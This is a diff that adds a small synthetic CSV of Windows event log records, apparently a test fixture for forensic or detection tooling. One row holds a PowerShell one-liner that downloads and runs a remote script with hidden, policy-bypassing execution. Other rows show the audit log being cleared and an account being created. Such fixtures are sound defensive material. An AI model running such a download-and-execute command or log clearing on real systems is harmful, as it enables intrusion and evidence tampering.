@@ -1,0 +1,5 @@
+RecordNumber,EventRecordId,TimeCreated,EventId,Level,Provider,Channel,Computer,UserId,MapDescription,UserName,RemoteHost,PayloadData1,PayloadData2,PayloadData3,PayloadData4,PayloadData5,PayloadData6,ExecutableInfo,SourceFile
+1,2001,2026-01-10 21:00:00.0000000,1102,Information,Microsoft-Windows-Eventlog,Security,WS01.acme.local,S-1-5-21-1-2-3-1001,The audit log was cleared,ACME\eve.hacker,,,,,,,,,Security.evtx
+2,2002,2026-01-10 21:05:00.0000000,4104,Information,Microsoft-Windows-PowerShell,Microsoft-Windows-PowerShell/Operational,WS01.acme.local,S-1-5-21-1-2-3-1001,,ACME\eve.hacker,,ScriptBlockText: IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.66/p.ps1') -ExecutionPolicy Bypass -WindowStyle Hidden,,,,,,,PowerShell.evtx
+3,2003,2026-01-10 21:10:00.0000000,4720,Information,Microsoft-Windows-Security-Auditing,Security,WS01.acme.local,S-1-5-18,A user account was created,,,TargetUserName: eve.hacker,,,,,,,Security.evtx
+4,2004,2026-01-10 21:15:00.0000000,4624,Information,Microsoft-Windows-Security-Auditing,Security,WS01.acme.local,S-1-5-18,Successfully logged on,ACME\jdoe,10.0.0.5,LogonType: 3,,,,,,,Security.evtx
